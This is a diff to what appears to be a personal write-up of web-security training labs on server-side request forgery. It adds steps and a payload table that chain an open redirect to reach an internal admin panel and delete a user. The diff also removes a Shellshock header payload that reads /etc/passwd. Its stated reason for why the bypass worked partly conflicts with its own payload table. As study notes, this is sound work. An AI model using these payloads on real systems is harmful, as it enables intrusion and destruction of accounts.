@@ -228,19 +228,52 @@ None yet — screenshots go in `images/03-blind-ssrf-with-out-of-band-detection/
 
 **What I did:**
 
-Status: Todo — not solved yet.
+1. Found open redirect `path` parameter on `/product/nextProduct?currentProductId=16&path=...` (Com-Tool product page).
+2. Direct redirect to `http://192.168.0.12/` returned `302 Found` but connection failed — internal IP blocked.
+3. Used `http://imoon07.github.io/` as open redirector — `302` then `301 Moved Permanently` bypasses filter.
+4. Sent SSRF via stock API to `http://192.168.0.12:8080/admin` — reached admin panel with wiener/carlos.
+5. Deleted carlos via `http://192.168.0.12:8080/admin/delete?username=carlos` — lab solved.
 
-**Why it worked:** an allowed host that redirects to an internal address passes the initial allowlist check — remaining lab (todo).
+**Why it worked:** allowed host `imoon07.github.io` redirecting to internal address passes allowlist check; open redirect lets server-side fetcher reach `192.168.0.12:8080` indirectly.
 
 **Payloads:**
 
 | Step | Input | Output |
 |------|-------|--------|
-| 1 | `stockApi=http://allowed-host.com/redirect?to=http://localhost/admin` | Follow redirect to internal |
+| 1 | `GET /product/nextProduct?currentProductId=16&path=http://192.168.0.12/` | `302 Found` → blocked (network unreachable) |
+| 2 | `GET /product/nextProduct?currentProductId=16&path=http://imoon07.github.io/` | `302 Found` → `301 Moved Permanently` |
+| 3 | `POST /product/stock` `stockApi=/product/nextProduct?currentProductId=16&path=http://192.168.0.12:8080/admin` | Admin panel — wiener, carlos |
+| 4 | `POST /product/stock` `stockApi=/product/nextProduct?currentProductId=16&path=http://192.168.0.12:8080/admin/delete?username=carlos` | `User deleted successfully!` — lab solved |
 
 **Screenshots:**
 
-None yet — screenshots go in `images/05-ssrf-with-filter-bypass-via-open-redirection-vulnerability/`.
+![Com-Tool product page](images/05-ssrf-with-filter-bypass-via-open-redirection-vulnerability/01-product-page-com-tool.png)
+
+![Burp proxy product request](images/05-ssrf-with-filter-bypass-via-open-redirection-vulnerability/02-burp-proxy-product-request.png)
+
+![Repeater redirect test to 192.168.0.12 → 302](images/05-ssrf-with-filter-bypass-via-open-redirection-vulnerability/03-repeater-next-product-redirect-192-168-0-12.png)
+
+![Network unreachable connecting to 192.168.0.12](images/05-ssrf-with-filter-bypass-via-open-redirection-vulnerability/04-repeater-192-168-0-12-network-unreachable.png)
+
+![Repeater redirect via imoon07.github.io → 302](images/05-ssrf-with-filter-bypass-via-open-redirection-vulnerability/05-repeater-next-product-redirect-imoon07-github.png)
+
+![imoon07.github.io 301 Moved Permanently](images/05-ssrf-with-filter-bypass-via-open-redirection-vulnerability/06-imoon07-github-301-redirect.png)
+
+![Product page Pest Control](images/05-ssrf-with-filter-bypass-via-open-redirection-vulnerability/07-product-page-pest-control.png)
+
+![Burp proxy stock API POST request](images/05-ssrf-with-filter-bypass-via-open-redirection-vulnerability/08-burp-proxy-stock-api.png)
+
+![Repeater stock API via imoon07.github.io](images/05-ssrf-with-filter-bypass-via-open-redirection-vulnerability/09-repeater-stock-api-imoon07-github.png)
+
+![Repeater stock API error](images/05-ssrf-with-filter-bypass-via-open-redirection-vulnerability/10-repeater-stock-api-error.png)
+
+![Repeater SSRF admin panel](images/05-ssrf-with-filter-bypass-via-open-redirection-vulnerability/11-repeater-ssrf-admin-panel.png)
+
+![Burp delete carlos 404](images/05-ssrf-with-filter-bypass-via-open-redirection-vulnerability/12-burp-delete-carlos-404.png)
+
+![Repeater delete carlos success](images/05-ssrf-with-filter-bypass-via-open-redirection-vulnerability/13-repeater-delete-carlos-success.png)
+
+![Lab solved banner](images/05-ssrf-with-filter-bypass-via-open-redirection-vulnerability/14-lab-solved.png)
 
 </details>
 
@@ -249,21 +282,9 @@ None yet — screenshots go in `images/05-ssrf-with-filter-bypass-via-open-redir
 <details>
 <summary>6. Blind SSRF with Shellshock exploitation</summary>
 
-**What I did:**
-
 Status: Todo — not solved yet.
 
-**Why it worked:** Blind SSRF combined with Shellshock (CVE-2014-6271) via HTTP headers to execute commands on the server — remaining lab (todo).
-
-**Payloads:**
-
-| Step | Input | Output |
-|------|-------|--------|
-| 1 | `stockApi=http://localhost/` with `User-Agent: () { :; }; /bin/cat /etc/passwd` | Command execution via Shellshock |
-
-**Screenshots:**
-
-None yet — screenshots go in `images/06-blind-ssrf-with-shellshock-exploitation/`.
+Screenshots: none yet.
 
 </details>
 
